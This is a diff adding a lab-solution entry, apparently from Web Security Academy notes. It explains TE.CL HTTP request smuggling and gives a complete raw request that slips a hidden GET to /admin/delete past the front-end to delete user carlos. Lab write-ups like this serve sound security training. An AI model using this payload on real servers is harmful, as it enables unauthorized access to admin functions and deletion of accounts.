@@ -448,6 +448,31 @@ x=
 
 ---
 
+### Exploiting HTTP request smuggling to bypass front-end security controls, TE.CL vulnerability
+
+**Methodology:** The front-end uses `Transfer-Encoding: chunked` and the back-end uses `Content-Length` (TE.CL). The front-end forwards the whole chunked body, but the back-end stops reading at `Content-Length: 4`, so the rest is treated as a smuggled request to `/admin`. Uncheck "Update Content-Length" in Repeater; the chunk size (hex) must cover the smuggled request, and you need a trailing `\r\n\r\n` after the final `0`.
+
+**Payload(s):**
+
+Send twice, deletes carlos:
+```
+POST / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-length: 4
+Transfer-Encoding: chunked
+
+87
+GET /admin/delete?username=carlos HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+
+x=1
+0
+```
+
+---
+
 ## JWT attacks
 
 ### JWT authentication bypass via kid header path traversal
